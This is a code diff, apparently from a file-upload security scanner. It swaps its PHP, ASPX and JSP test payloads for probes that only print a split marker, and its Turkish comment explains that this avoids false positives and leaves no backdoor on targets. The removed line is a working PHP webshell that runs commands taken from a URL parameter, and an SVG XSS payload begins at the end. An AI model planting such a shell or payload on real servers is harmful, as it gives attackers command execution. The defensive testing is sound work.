@@ -43,14 +43,18 @@ _JPEG_MAGIC = b"\xFF\xD8\xFF\xE0\x00\x10JFIF\x00\x01\x01\x01\x00H\x00H\x00\x00"
 _PNG_MAGIC = b"\x89PNG\r\n\x1a\n\x00\x00\x00\rIHDR"
 
 # ---------------------------------------------------------------------------
-# Webshell payloads (benign test markers — no destructive commands)
+# Execution probes (benign — only print a marker; no command execution, no backdoor)
 # ---------------------------------------------------------------------------
-_PHP_SHELL = b"<?php echo 'WS_PHP_EXEC_TEST'; if(isset($_GET['c'])){echo shell_exec($_GET['c']);}?>"
+# İşaret kaynakta PARÇALI durur, yalnız kod ÇALIŞIRSA birleşir: dosya düz metin
+# sunulduğunda (PHP çalışmıyor) işaret kaynağın içinde bulunup sahte "Critical RCE"
+# üretmesin. Komut çalıştırma kısmı yok: hedefte herkesin kullanabileceği bir arka
+# kapı bırakılmaz.
+_PHP_SHELL = b"<?php echo 'WS_PHP_'.'EXEC_TEST'; ?>"
 _ASPX_SHELL = (
     b"<%@ Page Language=\"C#\" %>"
-    b"<% Response.Write(\"WS_ASPX_EXEC_TEST\"); %>"
+    b"<% Response.Write(\"WS_ASPX_\" + \"EXEC_TEST\"); %>"
 )
-_JSP_SHELL = b"<% out.print(\"WS_JSP_EXEC_TEST\"); %>"
+_JSP_SHELL = b"<% out.print(\"WS_JSP_\" + \"EXEC_TEST\"); %>"
 _SVG_XSS = (
     b"<?xml version=\"1.0\" encoding=\"UTF-8\"?>"
     b"<svg xmlns=\"http://www.w3.org/2000/svg\">"
